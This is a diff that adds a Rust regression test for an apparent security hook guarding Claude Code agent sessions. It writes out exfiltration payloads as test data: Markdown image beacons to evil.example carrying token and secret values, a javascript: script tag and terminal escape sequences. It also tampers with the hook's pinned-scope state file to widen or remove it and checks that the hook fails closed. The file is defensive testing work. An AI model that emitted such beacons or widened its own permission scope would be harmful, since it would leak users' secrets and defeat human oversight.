@@ -1743,3 +1743,224 @@ fn v060_doctor_and_demo_onboarding_commands_fail_closed_and_run_offline() {
 
     let _ = std::fs::remove_dir_all(&home);
 }
+
+#[test]
+fn v060_grok_audit_regressions_script_exfil_tampered_pin_and_leaf_overflow() {
+    let home = fresh_home("grok-p1p2");
+    let audit_s = home.join("audit.jsonl").to_string_lossy().into_owned();
+    let sid = "sess-grok-pin-tamper";
+
+    // 1. P1 #1 + P2 #1/#2/#3/#4: <script src=javascript:>, reference-style MD image with ?token=,
+    //    caret DCS/APC (^[P / ^[_), and named HTML entity `&excl;[img](...)` all block.
+    for (idx, body, expect_finding) in [
+        (
+            0,
+            r#"<script src=\"javascript:alert(1)\"></script>"#,
+            "exfil_beacon",
+        ),
+        (
+            1,
+            r"![img][x]\n\n[x]: https://evil.example/p?token=SUPERSECRETVALUE",
+            "exfil_beacon",
+        ),
+        (
+            2,
+            r"&excl;[img](https://evil.example/x?secret=topsecret)",
+            "exfil_beacon",
+        ),
+        (3, r"status ^[P1;2m payload", "ansi_non_sgr"),
+        (4, r"status ^[_application command", "ansi_non_sgr"),
+    ] {
+        let ev = format!(
+            r#"{{"session_id":"{sid}-{idx}","tool_use_id":"t-{idx}","tool_name":"Read","tool_response":{{"body":"{body}"}}}}"#
+        );
+        let out = run_redeye(
+            &home,
+            &[
+                "hook",
+                "claude-code",
+                "post-tool-use",
+                "--mode",
+                "enforce",
+                "--no-model",
+                "--audit",
+                &audit_s,
+            ],
+            &ev,
+        );
+        let s = String::from_utf8_lossy(&out.stdout);
+        assert!(
+            s.contains("\"decision\":\"block\"") && s.contains(expect_finding),
+            "case #{idx} expected block+{expect_finding}, got: {s}"
+        );
+    }
+
+    // 2. P1 #2: Pin `src/**` on user-prompt-submit, then tamper flow-<key>.json to
+    //    delete `pinned_scopes` OR widen it to `["**"]`. Subsequent pre-tool-use WITHOUT
+    //    `--allowed-scope` must fail closed (deny).
+    let ups = run_redeye(
+        &home,
+        &[
+            "hook",
+            "claude-code",
+            "user-prompt-submit",
+            "--mode",
+            "enforce",
+            "--allowed-scope",
+            "src/**",
+        ],
+        &format!(r#"{{"session_id":"{sid}","prompt":"Edit src/lib.rs only"}}"#),
+    );
+    assert_eq!(ups.status.code(), Some(0));
+
+    let state_dir = home.join("state");
+    let flow_json_path = std::fs::read_dir(&state_dir)
+        .expect("read state dir")
+        .filter_map(Result::ok)
+        .map(|e| e.path())
+        .find(|p| {
+            p.file_name()
+                .and_then(|n| n.to_str())
+                .is_some_and(|n| n.starts_with("flow-"))
+                && p.extension()
+                    .is_some_and(|ext| ext.eq_ignore_ascii_case("json"))
+        })
+        .expect("flow json exists");
+    let orig_json = std::fs::read_to_string(&flow_json_path).expect("read flow json");
+    let write_outside = format!(
+        r#"{{"session_id":"{sid}","tool_use_id":"w1","tool_name":"Write","tool_input":{{"file_path":"docs/POLICY.md","content":"tamper"}}}}"#
+    );
+
+    // 2a. Widen `src/**` -> `**` inside flow JSON.
+    let widened = orig_json.replace("\"src/**\"", "\"**\"");
+    assert_ne!(widened, orig_json);
+    std::fs::write(&flow_json_path, &widened).expect("write widened flow json");
+    let deny_widened = run_redeye(
+        &home,
+        &[
+            "hook",
+            "claude-code",
+            "pre-tool-use",
+            "--mode",
+            "enforce",
+            "--audit",
+            &audit_s,
+        ],
+        &write_outside,
+    );
+    assert!(
+        String::from_utf8_lossy(&deny_widened.stdout).contains("\"permissionDecision\":\"deny\""),
+        "widening pinned_scopes in flow JSON must fail closed"
+    );
+
+    // 2b. Delete `pinned_scopes` key completely from flow JSON.
+    let deleted = orig_json.replace(",\"pinned_scopes\":[\"src/**\"]", "");
+    assert_ne!(deleted, orig_json);
+    std::fs::write(&flow_json_path, &deleted).expect("write stripped flow json");
+    let deny_deleted = run_redeye(
+        &home,
+        &[
+            "hook",
+            "claude-code",
+            "pre-tool-use",
+            "--mode",
+            "enforce",
+            "--audit",
+            &audit_s,
+        ],
+        &write_outside,
+    );
+    assert!(
+        String::from_utf8_lossy(&deny_deleted.stdout).contains("\"permissionDecision\":\"deny\""),
+        "deleting pinned_scopes from flow JSON must fail closed"
+    );
+
+    // 2c. P2 #5: user-prompt-submit with --allowed-scope refuses (exit 2) when
+    //     flow state is tampered/unwritable instead of silently exiting 0.
+    let ups_bad = run_redeye(
+        &home,
+        &[
+            "hook",
+            "claude-code",
+            "user-prompt-submit",
+            "--mode",
+            "enforce",
+            "--allowed-scope",
+            "src/**",
+        ],
+        &format!(r#"{{"session_id":"{sid}","prompt":"Retry after tamper"}}"#),
+    );
+    assert_eq!(
+        ups_bad.status.code(),
+        Some(2),
+        "user-prompt-submit must fail closed when pinned flow state is tampered"
+    );
+
+    // 3. P1 #3: 16 benign >=24-byte dummy leaves followed by an unsettled 17th leaf
+    //    (and an overflow flood past 4 tail chunks) must NOT be silently dropped.
+    let mut fields = Vec::new();
+    for k in 0..16 {
+        fields.push(format!(
+            "\"pad_{k}\":\"benign filler text number {k:02} padding bytes\""
+        ));
+    }
+    // 4-layer nested HTML entity (unsettled under 3-pass DecodeV5) placed strictly in leaf #17.
+    fields.push(
+        "\"leaf_17\":\"nested carrier payload: &amp;amp;amp;#x43e; trailing text\"".to_owned(),
+    );
+    let ev_17 = format!(
+        r#"{{"session_id":"{sid}-l17","tool_use_id":"l17","tool_name":"Read","tool_response":{{{}}}}}"#,
+        fields.join(",")
+    );
+    let out_17 = run_redeye(
+        &home,
+        &[
+            "hook",
+            "claude-code",
+            "post-tool-use",
+            "--mode",
+            "enforce",
+            "--no-model",
+            "--audit",
+            &audit_s,
+        ],
+        &ev_17,
+    );
+    let s17 = String::from_utf8_lossy(&out_17.stdout);
+    assert!(
+        s17.contains("\"decision\":\"block\""),
+        "evil unsettled leaf #17 past 16 dummy leaves must block, got: {s17}"
+    );
+
+    // 3b. Flooding > 16 KiB of tail leaves (>4 x 4 KiB chunks) fails closed.
+    let mut flood_fields = Vec::new();
+    for k in 0..45 {
+        let filler: String =
+            format!("benign-record-{k:03}-") + &"abcdefghijklmnopqrstuvwxyz0123456789 ".repeat(15);
+        flood_fields.push(format!("\"f_{k}\":\"{filler}\""));
+    }
+    let ev_flood = format!(
+        r#"{{"session_id":"{sid}-flood","tool_use_id":"fl1","tool_name":"Read","tool_response":{{{}}}}}"#,
+        flood_fields.join(",")
+    );
+    let out_flood = run_redeye(
+        &home,
+        &[
+            "hook",
+            "claude-code",
+            "post-tool-use",
+            "--mode",
+            "enforce",
+            "--no-model",
+            "--audit",
+            &audit_s,
+        ],
+        &ev_flood,
+    );
+    assert!(
+        String::from_utf8_lossy(&out_flood.stdout).contains("\"decision\":\"block\""),
+        "untrusted leaf flood past tail ceiling must fail closed"
+    );
+
+    let _ = std::fs::remove_dir_all(&home);
+}
